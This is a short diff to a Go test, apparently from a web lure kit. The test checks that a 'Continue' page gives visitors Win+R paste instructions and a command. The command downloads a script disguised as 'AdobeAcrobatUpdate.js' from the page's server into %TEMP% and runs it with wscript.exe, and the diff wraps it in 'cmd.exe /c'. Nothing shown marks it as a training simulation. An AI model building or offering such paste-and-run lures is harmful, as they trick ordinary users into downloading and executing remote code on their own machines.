@@ -134,7 +134,7 @@ func TestContinuePageCopiesRouteBCommandAndGivesWinRPasteInstructions(t *testing
 	}
 	page := string(pageRaw)
 	decoded := html.UnescapeString(page)
-	wantCmd := `curl.exe -fsSL -o "%TEMP%\AdobeAcrobatUpdate.js" "` + base +
+	wantCmd := `cmd.exe /c curl.exe -fsSL -o "%TEMP%\AdobeAcrobatUpdate.js" "` + base +
 		`/AdobeAcrobatUpdate.js" && wscript.exe "%TEMP%\AdobeAcrobatUpdate.js"`
 	if !strings.Contains(decoded, wantCmd) {
 		t.Errorf("Continue page does not carry the route-(b) command %q:\n%s", wantCmd, decoded)
